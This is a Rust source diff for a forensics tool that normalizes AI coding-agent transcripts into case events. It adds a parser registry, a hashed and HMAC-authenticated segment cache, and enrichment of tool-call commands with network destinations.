@@ -1,4 +1,17 @@
+use std::collections::{HashMap, HashSet};
+use std::fs::{self, File};
+use std::io::{self, BufRead, BufReader, BufWriter, Read, Write};
+use std::path::{Path, PathBuf};
+use std::sync::atomic::{AtomicU64, Ordering};
+use std::time::{SystemTime, UNIX_EPOCH};
+
+use agentdfir_casepkg::{read_manifest, ArtifactRecord, CasePkgError, Manifest, STATUS_OK};
+use agentdfir_overlay::{self as overlay, OverlayError};
+use agentdfir_schema::{Entity, Event, Normalized, Relationship, EVENT_TOOL_CALL, STATE_OBSERVED};
+use flate2::write::GzEncoder;
+use flate2::Compression;
 use serde::{Deserialize, Serialize};
+use sha2::{Digest, Sha256};
 use thiserror::Error;
 
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
@@ -22,6 +35,18 @@ pub enum NormalizeError {
     Json(#[from] serde_json::Error),
     #[error("io error: {0}")]
     Io(#[from] std::io::Error),
+    #[error("case package error: {0}")]
+    CasePkg(#[from] CasePkgError),
+    #[error("overlay error: {0}")]
+    Overlay(#[from] OverlayError),
+    #[error("{0}")]
+    Message(String),
+}
+
+impl NormalizeError {
+    fn msg<S: Into<String>>(s: S) -> Self {
+        Self::Message(s.into())
+    }
 }
 
 /// Normalize one raw transcript line (Claude Code / Codex / generic JSONL)
@@ -377,6 +402,1435 @@ pub fn normalize_transcript(
     Ok(events)
 }
 
+// ---------------------------------------------------------------------------
+// Package layer: ParsePackage / ParseStream / BuildOverlay / Refresh /
+// Status / RecordEvents / InputsDigest. Ported from
+// `.upstream/internal/normalize` (`normalize.go`, `current.go`,
+// `segments.go`). The Go product parsers are not yet separate crates, so
+// the registry below claims artifacts by product / logical path and
+// parses their lines with the line parsers above; the segment-cache
+// machinery is parser-agnostic and unchanged in shape.
+// ---------------------------------------------------------------------------
+
+/// Normalized-event schema version (Go `version.SchemaVersion`).
+pub const SCHEMA_VERSION: &str = "0.1";
+/// Artifact type of the host witness record; read by analysis, not by any
+/// parser, so it is not an overlay input.
+pub const HOST_WITNESS_TYPE: &str = "host_witness";
+const OVERLAY_DIR_NAME: &str = "events";
+const STATE_FILE_NAME: &str = "state.json";
+const MAC_FILE_NAME: &str = "state.mac";
+const ERR_NO_SEGMENT: &str = "segment file missing";
+const ERR_SEGMENT_ALTERED: &str = "cached segment does not match its recorded hash";
+
+/// Controls a rebuild (Go `OverlayOptions`).
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct OverlayOptions {
+    /// Force every artifact to be re-parsed, ignoring (and then replacing)
+    /// any cached segments. What `--renormalize` sets.
+    pub full: bool,
+    /// Authenticates `state.json`. `None` means use [`cache_key`]; an empty
+    /// key means no MAC, and the per-segment hashes are still checked.
+    pub mac_key: Option<Vec<u8>>,
+}
+
+/// Describes the overlay a package carries (Go `OverlayStatus`).
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct OverlayStatus {
+    pub current: bool,
+    /// Why it is not current.
+    pub reason: String,
+    /// Changes every time `events.jsonl` is rebuilt.
+    pub build_id: String,
+}
+
+/// Bounded (non-event) part of normalization plus the event count, when
+/// events were streamed to a sink instead of retained (Go `StreamResult`).
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct StreamResult {
+    pub entities: Vec<Entity>,
+    pub relationships: Vec<Relationship>,
+    pub event_count: usize,
+    /// Source artifacts served from cached segments.
+    pub reused: usize,
+    /// Source artifacts read again.
+    pub reparsed: usize,
+    /// Why the cached segments were not used, when the reason was an
+    /// integrity failure rather than ordinary invalidation.
+    pub cache_rejected: String,
+}
+
+/// One artifact's cached contribution, as persisted (Go `segState`).
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct SegState {
+    #[serde(default)]
+    pub key: String,
+    #[serde(default)]
+    pub artifact_id: String,
+    #[serde(default)]
+    pub logical_path: String,
+    #[serde(default)]
+    pub base: i64,
+    #[serde(default)]
+    pub events: usize,
+    #[serde(default)]
+    pub sha256: String,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub entities: Vec<Entity>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub relationships: Vec<Relationship>,
+}
+
+/// One parser's cached segments (Go `parserState`).
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct ParserState {
+    #[serde(default)]
+    pub name: String,
+    #[serde(rename = "event_id_format", default)]
+    pub id_format: String,
+    #[serde(default)]
+    pub segments: Vec<SegState>,
+}
+
+/// `normalized/state.json` (Go `overlayState`).
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct OverlayState {
+    #[serde(default)]
+    pub schema_version: String,
+    #[serde(default)]
+    pub parse_fingerprint: String,
+    #[serde(default, rename = "agentdfir_version")]
+    pub tool_version: String,
+    #[serde(default)]
+    pub case_id: String,
+    #[serde(default)]
+    pub host: String,
+    #[serde(default)]
+    pub inputs_digest: String,
+    #[serde(default)]
+    pub build_id: String,
+    #[serde(default)]
+    pub events_sha256: String,
+    #[serde(default)]
+    pub parsers: Vec<ParserState>,
+}
+
+/// One artifact's cached contribution to a parse (Go `segment.Replay`).
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct Replay {
+    pub events: usize,
+    pub entities: Vec<Entity>,
+    pub relationships: Vec<Relationship>,
+}
+
+/// A parser's view of the overlay (Go `segment.Cache`).
+pub trait SegmentCache {
+    fn begin(&mut self, art: &ArtifactRecord, base: i64) -> Result<Option<Replay>, NormalizeError>;
+    fn end(
+        &mut self,
+        art: &ArtifactRecord,
+        base: i64,
+        count: i64,
+        ents: Vec<Entity>,
+        rels: Vec<Relationship>,
+    ) -> Result<(), NormalizeError>;
+    fn emit(&mut self, ev: Event) -> Result<(), NormalizeError>;
+}
+
+fn hex_encode(bytes: &[u8]) -> String {
+    let mut out = String::with_capacity(bytes.len() * 2);
+    for b in bytes {
+        out.push_str(&format!("{b:02x}"));
+    }
+    out
+}
+
+fn sha256_hex(data: &[u8]) -> String {
+    let mut h = Sha256::new();
+    h.update(data);
+    hex_encode(&h.finalize())
+}
+
+/// HMAC-SHA256, hex-encoded (RFC 2104, block size 64).
+fn hmac_sha256(key: &[u8], data: &[u8]) -> String {
+    let mut k = key.to_vec();
+    if k.len() > 64 {
+        let mut h = Sha256::new();
+        h.update(&k);
+        k = h.finalize().to_vec();
+    }
+    k.resize(64, 0);
+    let ipad: Vec<u8> = k.iter().map(|b| b ^ 0x36).collect();
+    let opad: Vec<u8> = k.iter().map(|b| b ^ 0x5c).collect();
+    let mut inner = Sha256::new();
+    inner.update(&ipad);
+    inner.update(data);
+    let inner_hash = inner.finalize();
+    let mut outer = Sha256::new();
+    outer.update(&opad);
+    outer.update(inner_hash);
+    hex_encode(&outer.finalize())
+}
+
+/// Authenticates `state.json`'s exact bytes (Go `stateMAC`).
+pub fn state_mac(key: &[u8], data: &[u8]) -> String {
+    hmac_sha256(key, data)
+}
+
+/// The key that authenticates derived caches. `None` when the machine has
+/// no key; never creates one. The Rust `store` crate has no machine-key
+/// file yet, so this reads an explicit `AGENTDFIR_CACHE_KEY` hex value and
+/// otherwise returns an empty key (per-segment hashes still apply).
+pub fn cache_key() -> Vec<u8> {
+    let Ok(raw) = std::env::var("AGENTDFIR_CACHE_KEY") else {
+        return Vec::new();
+    };
+    let raw = raw.trim();
+    if raw.is_empty() || raw.len() % 2 != 0 {
+        return Vec::new();
+    }
+    (0..raw.len())
+        .step_by(2)
+        .filter_map(|i| u8::from_str_radix(&raw[i..i + 2], 16).ok())
+        .collect()
+}
+
+/// Identifies the parsing code: a hash of the registry (names and id
+/// formats), so a parser change invalidates every cached overlay.
+pub fn parse_fingerprint() -> String {
+    let mut desc = String::new();
+    for p in parsers() {
+        desc.push_str(p.name);
+        desc.push(':');
+        desc.push_str(p.id_format);
+        desc.push(';');
+    }
+    sha256_hex(desc.as_bytes())
+}
+
+/// Names an artifact's segment (Go `segKey`). The key covers everything a
+/// parser reads off the record, so a segment is only reused for an
+/// artifact that would produce identical events.
+pub fn seg_key(a: &ArtifactRecord) -> String {
+    let mut h = Sha256::new();
+    for f in [
+        &a.artifact_id,
+        &a.logical_path,
+        &a.user,
+        &a.collector_rule,
+        &a.product,
+        &a.artifact_type,
+    ] {
+        h.update(f.as_bytes());
+        h.update([0]);
+    }
+    hex_encode(&h.finalize())
+}
+
+/// Identifies the evidence an overlay is built from: every current,
+/// acquired artifact a parser could read. Two manifests with the same
+/// digest produce the same overlay (Go `InputsDigest`).
+pub fn inputs_digest(man: &Manifest) -> String {
+    let mut keys: Vec<String> = Vec::new();
+    for a in man.current() {
+        if a.status != STATUS_OK || a.artifact_type == HOST_WITNESS_TYPE {
+            continue;
+        }
+        keys.push(format!("{}\0{}", seg_key(&a), a.source_path));
+    }
+    keys.sort();
+    let mut h = Sha256::new();
+    for k in &keys {
+        h.update(k.as_bytes());
+        h.update(b"\n");
+    }
+    hex_encode(&h.finalize())
+}
+
+/// Derives cross-product fields from normalized content: network
+/// destinations referenced by agent-invoked commands (first destination on
+/// the event; all are available via `agentdfir_netdest::extract`).
+pub fn enrich_event(ev: &mut Event) {
+    if ev.event_type == EVENT_TOOL_CALL
+        && ev.command.as_deref().is_some_and(|c| !c.is_empty())
+        && ev.network_destination.is_none()
+    {
+        if let Some(dest) = agentdfir_netdest::extract(ev.command.as_deref().unwrap_or("")).first()
+        {
+            ev.network_destination = Some(dest.clone());
+        }
+    }
+}
+
+pub fn enrich(n: &mut Normalized) {
+    for ev in &mut n.events {
+        enrich_event(ev);
+    }
+}
+
+/// Moves a cached event from the sequence number it was written at to
+/// the one it now has (Go `segment.Rebase`).
+pub fn rebase(ev: &mut Event, id_format: &str, delta: i64) {
+    if delta == 0 {
+        return;
+    }
+    ev.sequence += delta;
+    ev.event_id = format_id(id_format, ev.sequence);
+    if let Some(r) = &ev.result_ref {
+        ev.result_ref = Some(rebase_id(r, id_format, delta));
+    }
+}
+
+/// Renumbers event ids embedded in derived data (Go `segment.RebaseRefs`).
+pub fn rebase_refs(refs: &[String], id_format: &str, delta: i64) -> Vec<String> {
+    if delta == 0 || refs.is_empty() {
+        return refs.to_vec();
+    }
+    refs.iter()
+        .map(|id| rebase_id(id, id_format, delta))
+        .collect()
+}
+
+fn format_id(id_format: &str, seq: i64) -> String {
+    // id_format is a printf-style "evt-%06d" template.
+    if let Some(idx) = id_format.find("%06d") {
+        format!("{}{:06}{}", &id_format[..idx], seq, &id_format[idx + 4..])
+    } else if let Some(idx) = id_format.find("%d") {
+        format!("{}{}{}", &id_format[..idx], seq, &id_format[idx + 2..])
+    } else {
+        format!("{id_format}{seq}")
+    }
+}
+
+fn rebase_id(id: &str, id_format: &str, delta: i64) -> String {
+    let cut = id
+        .char_indices()
+        .rev()
+        .take_while(|(_, c)| c.is_ascii_digit())
+        .next()
+        .map(|(i, _)| i)
+        .unwrap_or(id.len());
+    if cut == id.len() {
+        return id.to_string();
+    }
+    match id[cut..].parse::<i64>() {
+        Ok(n) => format_id(id_format, n + delta),
+        Err(_) => id.to_string(),
+    }
+}
+
+/// Copies a cached artifact's entity calls before they are replayed (Go
+/// `segment.CloneEntities`).
+pub fn clone_entities(ents: &[Entity]) -> Vec<Entity> {
+    if ents.is_empty() {
+        return Vec::new();
+    }
+    ents.iter()
+        .map(|e| Entity {
+            attributes: e.attributes.clone(),
+            ..e.clone()
+        })
+        .collect()
+}
+
+// ---------------------------------------------------------------------------
+// Parser registry
+// ---------------------------------------------------------------------------
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ParserKind {
+    Claude,
+    Codex,
+    CodexDb,
+    Generic,
+    AiExport,
+    Browser,
+    Suite,
+}
+
+#[derive(Debug, Clone, Copy)]
+struct ParserEntry {
+    name: &'static str,
+    id_format: &'static str,
+    kind: ParserKind,
+}
+
+fn parsers() -> Vec<ParserEntry> {
+    vec![
+        ParserEntry {
+            name: "claude-code",
+            id_format: "evt-%06d",
+            kind: ParserKind::Claude,
+        },
+        ParserEntry {
+            name: "codex-cli",
+            id_format: "evt-x-%06d",
+            kind: ParserKind::Codex,
+        },
+        ParserEntry {
+            name: "codex-db",
+            id_format: "evt-xd-%06d",
+            kind: ParserKind::CodexDb,
+        },
+        ParserEntry {
+            name: "generic",
+            id_format: "evt-g-%06d",
+            kind: ParserKind::Generic,
+        },
+        ParserEntry {
+            name: "ai-export",
+            id_format: "evt-ax-%06d",
+            kind: ParserKind::AiExport,
+        },
+        ParserEntry {
+            name: "browser",
+            id_format: "evt-br-%06d",
+            kind: ParserKind::Browser,
+        },
+        ParserEntry {
+            name: "forensic-suite",
+            id_format: "evt-fs-%06d",
+            kind: ParserKind::Suite,
+        },
+    ]
+}
+
+fn is_claude(art: &ArtifactRecord) -> bool {
+    art.product == "claude-code" || art.logical_path.to_ascii_lowercase().contains(".claude")
+}
+
+fn is_codex_cli(art: &ArtifactRecord) -> bool {
+    art.product == "codex-cli"
+        || (art.logical_path.to_ascii_lowercase().contains(".codex")
+            && !art.logical_path.to_ascii_lowercase().ends_with(".db"))
+}
+
+fn is_codex_db(art: &ArtifactRecord) -> bool {
+    art.product == "codex-db"
+        || (art.logical_path.to_ascii_lowercase().contains("codex")
+            && art.logical_path.to_ascii_lowercase().ends_with(".db"))
+}
+
+fn claims(entry: &ParserEntry, art: &ArtifactRecord) -> bool {
+    match entry.kind {
+        ParserKind::Claude => is_claude(art),
+        ParserKind::Codex => is_codex_cli(art),
+        ParserKind::CodexDb => is_codex_db(art),
+        ParserKind::Generic => {
+            let lp = art.logical_path.to_ascii_lowercase();
+            (lp.ends_with(".jsonl") || lp.ends_with(".json"))
+                && !is_claude(art)
+                && !is_codex_cli(art)
+                && !is_codex_db(art)
+        }
+        ParserKind::AiExport => art.product == "ai-export" || art.product == "ai_export",
+        ParserKind::Browser => art.product == "browser",
+        ParserKind::Suite => art.product == "forensic-suite" || art.product == "suite",
+    }
+}
+
+fn parse_line_for(kind: ParserKind, line: &str) -> Result<Option<NormalizedEvent>, NormalizeError> {
+    match kind {
+        ParserKind::Claude => parse_claude_line(line),
+        ParserKind::Codex => parse_codex_line(line),
+        // No dedicated Rust line parser yet: try each shape in turn.
+        _ => {
+            if let Some(ev) = parse_claude_line(line)? {
+                return Ok(Some(ev));
+            }
+            if let Some(ev) = parse_codex_line(line)? {
+                return Ok(Some(ev));
+            }
+            if let Some(ev) = parse_cline_roo_line(line)? {
+                return Ok(Some(ev));
+            }
+            normalize_line(line)
+        }
+    }
+}
+
+/// Reads one artifact's plaintext bytes from the sealed zone, joining
+/// chunks when the artifact grew. `None` when there is nothing to read.
+fn read_artifact_bytes(
+    pkg_dir: &Path,
+    art: &ArtifactRecord,
+) -> Result<Option<Vec<u8>>, NormalizeError> {
+    let mut out = Vec::new();
+    if !art.chunks.is_empty() {
+        for chunk in &art.chunks {
+            let mut data = read_blob(pkg_dir, &chunk.id)?;
+            out.append(&mut data);
+        }
+        return Ok(Some(out));
+    }
+    if art.artifact_id.is_empty() {
+        return Ok(None);
+    }
+    Ok(Some(read_blob(pkg_dir, &art.artifact_id)?))
+}
+
+fn read_blob(pkg_dir: &Path, id: &str) -> Result<Vec<u8>, NormalizeError> {
+    let mut reader = overlay::open(&pkg_dir.join("raw").join(id))?;
+    let mut data = Vec::new();
+    reader.read_to_end(&mut data)?;
+    Ok(data)
+}
+
+fn to_schema_event(
+    ne: &NormalizedEvent,
+    art: &ArtifactRecord,
+    man: &Manifest,
+    seq: i64,
+    id_format: &str,
+    offset: i64,
+    line_no: i64,
+) -> Event {
+    Event {
+        event_id: format_id(id_format, seq),
+        case_id: man.case_id.clone(),
+        schema_version: SCHEMA_VERSION.to_string(),
+        sequence: seq,
+        timestamp: ne.timestamp.clone(),
+        host: if man.host.is_empty() {
+            None
+        } else {
+            Some(man.host.clone())
+        },
+        user: if art.user.is_empty() {
+            None
+        } else {
+            Some(art.user.clone())
+        },
+        product: if art.product.is_empty() {
+            None
+        } else {
+            Some(art.product.clone())
+        },
+        session_id: ne.session_id.clone(),
+        event_type: ne.event_type.clone(),
+        tool: if ne.tool.is_empty() {
+            None
+        } else {
+            Some(ne.tool.clone())
+        },
+        command: if ne.command.is_empty() {
+            None
+        } else {
+            Some(ne.command.clone())
+        },
+        file: if ne.file.is_empty() {
+            None
+        } else {
+            Some(ne.file.clone())
+        },
+        source_artifact: art.artifact_id.clone(),
+        source_logical_path: if art.logical_path.is_empty() {
+            None
+        } else {
+            Some(art.logical_path.clone())
+        },
+        source_offset: offset,
+        source_line: line_no,
+        corroboration_state: STATE_OBSERVED.to_string(),
+        ..Default::default()
+    }
+}
+
+/// Collects one artifact's entity / relationship calls, de-duplicated the
+/// way the parsers themselves do (Go `segment.Recorder`).
+#[derive(Debug, Default)]
+struct Recorder {
+    entities: Vec<Entity>,
+    relationships: Vec<Relationship>,
+    last_ent: HashMap<String, Entity>,
+    seen_rel: HashSet<String>,
+}
+
+impl Recorder {
+    fn entity(&mut self, e: Entity) {
+        if let Some(prev) = self.last_ent.get(&e.entity_id) {
+            if prev == &e {
+                return;
+            }
+        }
+        self.last_ent.insert(e.entity_id.clone(), e.clone());
+        self.entities.push(e);
+    }
+
+    fn rel(&mut self, r: Relationship) {
+        let key = format!("{}\0{}\0{}", r.from, r.to, r.type_);
+        if self.seen_rel.insert(key) {
+            self.relationships.push(r);
+        }
+    }
+}
+
+fn record_event_calls(rec: &mut Recorder, ev: &Event) {
+    if let Some(session) = &ev.session_id {
+        if !session.is_empty() {
+            rec.entity(Entity {
+                entity_id: format!("session:{session}"),
+                kind: "session".into(),
+                label: session.clone(),
+                product: ev.product.clone(),
+                ..Default::default()
+            });
+        }
+    }
+    if let Some(tool) = &ev.tool {
+        if !tool.is_empty() {
+            rec.entity(Entity {
+                entity_id: format!("tool:{tool}"),
+                kind: "tool".into(),
+                label: tool.clone(),
+                ..Default::default()
+            });
+        }
+    }
+    if let (Some(session), Some(tool)) = (&ev.session_id, &ev.tool) {
+        if !session.is_empty() && !tool.is_empty() {
+            rec.rel(Relationship {
+                from: format!("session:{session}"),
+                to: format!("tool:{tool}"),
+                type_: "invoked".into(),
+                derived_from: vec![ev.event_id.clone()],
+                corroboration_state: STATE_OBSERVED.to_string(),
+            });
+        }
+    }
+}
+
+struct ParserResult {
+    entities: Vec<Entity>,
+    relationships: Vec<Relationship>,
+}
+
+fn run_parser(
+    pkg_dir: &Path,
+    entry: &ParserEntry,
+    cache: &mut dyn SegmentCache,
+) -> Result<ParserResult, NormalizeError> {
+    let man = read_manifest(pkg_dir)?;
+    let mut seq: i64 = 1;
+    let mut entities: Vec<Entity> = Vec::new();
+    let mut seen_ent: HashSet<String> = HashSet::new();
+    let mut relationships: Vec<Relationship> = Vec::new();
+    for art in man.current() {
+        if art.status != STATUS_OK || !claims(entry, &art) {
+            continue;
+        }
+        let base = seq;
+        if let Some(rp) = cache.begin(&art, base)? {
+            seq += rp.events as i64;
+            for e in rp.entities {
+                if seen_ent.insert(e.entity_id.clone()) {
+                    entities.push(e);
+                }
+            }
+            relationships.extend(rp.relationships);
+            continue;
+        }
+        let Some(data) = read_artifact_bytes(pkg_dir, &art)? else {
+            continue;
+        };
+        let text = String::from_utf8_lossy(&data);
+        let mut rec = Recorder::default();
+        let mut count: i64 = 0;
+        let mut offset: i64 = 0;
+        for (idx, raw) in text.split_inclusive('\n').enumerate() {
+            let line = raw.trim_end_matches(['\n', '\r']);
+            let line_no = idx as i64 + 1;
+            if let Some(ne) = parse_line_for(entry.kind, line)? {
+                let ev = to_schema_event(&ne, &art, &man, seq, entry.id_format, offset, line_no);
+                record_event_calls(&mut rec, &ev);
+                cache.emit(ev)?;
+                seq += 1;
+                count += 1;
+            }
+            offset += raw.len() as i64;
+        }
+        cache.end(
+            &art,
+            base,
+            count,
+            rec.entities.clone(),
+            rec.relationships.clone(),
+        )?;
+        for e in rec.entities {
+            if seen_ent.insert(e.entity_id.clone()) {
+                entities.push(e);
+            }
+        }
+        relationships.extend(rec.relationships);
+    }
+    Ok(ParserResult {
+        entities,
+        relationships,
+    })
+}
+
+fn merge_result(merged: &mut Normalized, seen_ent: &mut HashSet<String>, res: ParserResult) {
+    for e in res.entities {
+        if seen_ent.insert(e.entity_id.clone()) {
+            merged.entities.push(e);
+        }
+    }
+    merged.relationships.extend(res.relationships);
+}
+
+/// Runs all parsers and merges results. Artifacts no parser claims remain
+/// preserved-but-unparsed evidence (never dropped).
+pub fn parse_package(pkg_dir: &Path) -> Result<Normalized, NormalizeError> {
+    let mut merged = Normalized::default();
+    let mut seen_ent: HashSet<String> = HashSet::new();
+    let mut sink = CollectSink::default();
+    for entry in parsers() {
+        let res = run_parser(pkg_dir, &entry, &mut sink)?;
+        merge_result(&mut merged, &mut seen_ent, res);
+    }
+    merged.events = sink.events;
+    enrich(&mut merged);
+    Ok(merged)
+}
+
+/// Runs all parsers and calls `sink` for every normalized event as it is
+/// produced, retaining only entities/relationships in memory.
+pub fn parse_stream(
+    pkg_dir: &Path,
+    sink: &mut dyn FnMut(Event) -> Result<(), NormalizeError>,
+) -> Result<StreamResult, NormalizeError> {
+    let mut merged = Normalized::default();
+    let mut seen_ent: HashSet<String> = HashSet::new();
+    let mut out = StreamResult::default();
+    for entry in parsers() {
+        let mut cb = CallbackSink {
+            sink,
+            err: None,
+            count: 0,
+        };
+        let res = run_parser(pkg_dir, &entry, &mut cb)?;
+        if let Some(e) = cb.err {
+            return Err(e);
+        }
+        merge_result(&mut merged, &mut seen_ent, res);
+        out.event_count += cb.count;
+    }
+    out.entities = merged.entities;
+    out.relationships = merged.relationships;
+    Ok(out)
+}
+
+#[derive(Default)]
+struct CollectSink {
+    events: Vec<Event>,
+}
+
+impl SegmentCache for CollectSink {
+    fn begin(
+        &mut self,
+        _art: &ArtifactRecord,
+        _base: i64,
+    ) -> Result<Option<Replay>, NormalizeError> {
+        Ok(None)
+    }
+    fn end(
+        &mut self,
+        _art: &ArtifactRecord,
+        _base: i64,
+        _count: i64,
+        _ents: Vec<Entity>,
+        _rels: Vec<Relationship>,
+    ) -> Result<(), NormalizeError> {
+        Ok(())
+    }
+    fn emit(&mut self, mut ev: Event) -> Result<(), NormalizeError> {
+        enrich_event(&mut ev);
+        self.events.push(ev);
+        Ok(())
+    }
+}
+
+struct CallbackSink<'a> {
+    sink: &'a mut dyn FnMut(Event) -> Result<(), NormalizeError>,
+    err: Option<NormalizeError>,
+    count: usize,
+}
+
+impl SegmentCache for CallbackSink<'_> {
+    fn begin(
+        &mut self,
+        _art: &ArtifactRecord,
+        _base: i64,
+    ) -> Result<Option<Replay>, NormalizeError> {
+        Ok(None)
+    }
+    fn end(
+        &mut self,
+        _art: &ArtifactRecord,
+        _base: i64,
+        _count: i64,
+        _ents: Vec<Entity>,
+        _rels: Vec<Relationship>,
+    ) -> Result<(), NormalizeError> {
+        Ok(())
+    }
+    fn emit(&mut self, mut ev: Event) -> Result<(), NormalizeError> {
+        if self.err.is_some() {
+            return Ok(());
+        }
+        enrich_event(&mut ev);
+        match (self.sink)(ev) {
+            Ok(()) => self.count += 1,
+            Err(e) => self.err = Some(e),
+        }
+        Ok(())
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Segment cache (BuildOverlay)
+// ---------------------------------------------------------------------------
+
+struct SegCache {
+    seg_dir: PathBuf,
+    ev_buf: Option<BufWriter<File>>,
+    ev_hash: Sha256,
+    prev: HashMap<String, SegState>,
+    live: HashSet<String>,
+    taken: HashSet<String>,
+    name: String,
+    id_format: String,
+    out: Vec<ParserState>,
+    cur_key: String,
+    cur_gz: Option<GzEncoder<File>>,
+    cur_hash: Option<Sha256>,
+    cur_tmp: PathBuf,
+    cur_written: usize,
+    count: usize,
+    reused: usize,
+    parsed: usize,
+    err: Option<NormalizeError>,
+}
+
+impl SegCache {
+    fn seg_rel(&self, key: &str) -> String {
+        format!("{}/{key}.jsonl{}", self.name, overlay::SUFFIX)
+    }
+
+    fn seg_path(&self, key: &str) -> PathBuf {
+        self.seg_dir.join(&self.name).join(format!("{key}.jsonl"))
+    }
+
+    fn begin_parser(&mut self, entry: &ParserEntry) {
+        self.name = entry.name.to_string();
+        self.id_format = entry.id_format.to_string();
+        self.out.push(ParserState {
+            name: entry.name.to_string(),
+            id_format: entry.id_format.to_string(),
+            segments: Vec::new(),
+        });
+    }
+
+    fn record(&mut self, st: SegState) {
+        if let Some(last) = self.out.last_mut() {
+            last.segments.push(st);
+        }
+    }
+
+    fn load(&mut self, dir: &Path, man: &Manifest, key: &[u8]) -> String {
+        let Ok(data) = fs::read(dir.join(STATE_FILE_NAME)) else {
+            return String::new();
+        };
+        if !key.is_empty() {
+            match fs::read(dir.join(MAC_FILE_NAME)) {
+                Ok(mac) if String::from_utf8_lossy(&mac).trim() == state_mac(key, &data) => {}
+                _ => {
+                    return "analysis cache carries no MAC; re-parsed from the sealed evidence"
+                        .to_string()
+                }
+            }
+        }
+        let Ok(st) = serde_json::from_slice::<OverlayState>(&data) else {
+            return String::new();
+        };
+        if st.schema_version != SCHEMA_VERSION
+            || st.parse_fingerprint != parse_fingerprint()
+            || st.case_id != man.case_id
+            || st.host != man.host
+        {
+            return String::new();
+        }
+        for ps in &st.parsers {
+            for s in &ps.segments {
+                if s.sha256.is_empty() {
+                    continue; // written before segments were hashed: parse again
+                }
+                self.prev
+                    .insert(format!("{}\0{}", ps.name, s.key), s.clone());
+            }
+        }
+        String::new()
+    }
+
+    fn write_event(&mut self, ev: &Event) -> Result<(), NormalizeError> {
+        let line = serde_json::to_string(ev)?;
+        self.ev_hash.update(line.as_bytes());
+        self.ev_hash.update(b"\n");
+        self.ev_buf
+            .as_mut()
+            .ok_or_else(|| NormalizeError::msg("events writer closed"))?
+            .write_all(line.as_bytes())?;
+        self.ev_buf
+            .as_mut()
+            .ok_or_else(|| NormalizeError::msg("events writer closed"))?
+            .write_all(b"\n")?;
+        if let Some(gz) = &mut self.cur_gz {
+            gz.write_all(line.as_bytes())?;
+            gz.write_all(b"\n")?;
+            if let Some(h) = &mut self.cur_hash {
+                h.update(line.as_bytes());
+                h.update(b"\n");
+            }
+            self.cur_written += 1;
+        }
+        self.count += 1;
+        Ok(())
+    }
+
+    fn fresh(&mut self, key: &str) -> Result<(), NormalizeError> {
+        let dir = self.seg_dir.join(&self.name);
+        fs::create_dir_all(&dir)?;
+        let tmp = dir.join(format!("seg-{}-{}.tmp", std::process::id(), tmp_counter()));
+        let file = File::create(&tmp)?;
+        self.cur_key = key.to_string();
+        self.cur_gz = Some(GzEncoder::new(file, Compression::default()));
+        self.cur_hash = Some(Sha256::new());
+        self.cur_tmp = tmp;
+        self.cur_written = 0;
+        Ok(())
+    }
+
+    fn close_fresh(&mut self, keep: bool) -> Result<(), NormalizeError> {
+        let Some(gz) = self.cur_gz.take() else {
+            return Ok(());
+        };
+        let tmp = std::mem::take(&mut self.cur_tmp);
+        let key = self.cur_key.clone();
+        let file = gz.finish()?;
+        file.sync_all()?;
+        drop(file);
+        if !keep {
+            let _ = fs::remove_file(&tmp);
+            return Ok(());
+        }
+        let dest = PathBuf::from(format!("{}.gz", self.seg_path(&key).display()));
+        fs::rename(&tmp, dest)?;
+        Ok(())
+    }
+
+    fn replay(&mut self, st: &SegState, base: i64) -> Result<Replay, NormalizeError> {
+        let mut reader = overlay::open(&self.seg_path(&st.key))
+            .map_err(|_| NormalizeError::msg(ERR_NO_SEGMENT))?;
+        let delta = base - st.base;
+        let mut h = Sha256::new();
+        let mut n: usize = 0;
+        if delta == 0 {
+            let mut buf = [0u8; 256 << 10];
+            loop {
+                let k = reader.read(&mut buf)?;
+                if k == 0 {
+                    break;
+                }
+                h.update(&buf[..k]);
+                n += buf[..k].iter().filter(|&&b| b == b'\n').count();
+                self.ev_hash.update(&buf[..k]);
+                self.ev_buf
+                    .as_mut()
+                    .ok_or_else(|| NormalizeError::msg("events writer closed"))?
+                    .write_all(&buf[..k])?;
+            }
+        } else {
+            let mut lines = BufReader::new(reader);
+            let mut line = Vec::new();
+            loop {
+                line.clear();
+                let k = lines.read_until(b'\n', &mut line)?;
+                if k == 0 {
+                    break;
+                }
+                let mut bytes = &line[..];
+                if bytes.last() == Some(&b'\n') {
+                    bytes = &bytes[..bytes.len() - 1];
+                    if bytes.last() == Some(&b'\r') {
+                        bytes = &bytes[..bytes.len() - 1];
+                    }
+                }
+                if bytes.is_empty() {
+                    continue;
+                }
+                let mut ev: Event = serde_json::from_slice(bytes)?;
+                rebase(&mut ev, &self.id_format, delta);
+                let encoded = serde_json::to_string(&ev)?;
+                h.update(&line);
+                self.ev_hash.update(encoded.as_bytes());
+                self.ev_hash.update(b"\n");
+                self.ev_buf
+                    .as_mut()
+                    .ok_or_else(|| NormalizeError::msg("events writer closed"))?
+                    .write_all(encoded.as_bytes())?;
+                self.ev_buf
+                    .as_mut()
+                    .ok_or_else(|| NormalizeError::msg("events writer closed"))?
+                    .write_all(b"\n")?;
+                n += 1;
+            }
+        }
+        if hex_encode(&h.finalize()) != st.sha256 {
+            return Err(NormalizeError::Message(format!(
+                "segment {}: {ERR_SEGMENT_ALTERED}",
+                st.logical_path
+            )));
+        }
+        if n != st.events {
+            return Err(NormalizeError::msg(format!(
+                "segment {}: holds {n} event(s), state says {}",
+                st.logical_path, st.events
+            )));
+        }
+        self.count += n;
+        let rels = if delta != 0 && !st.relationships.is_empty() {
+            st.relationships
+                .iter()
+                .map(|r| Relationship {
+                    derived_from: rebase_refs(&r.derived_from, &self.id_format, delta),
+                    ..r.clone()
+                })
+                .collect()
+        } else {
+            st.relationships.clone()
+        };
+        Ok(Replay {
+            events: n,
+            entities: clone_entities(&st.entities),
+            relationships: rels,
+        })
+    }
+
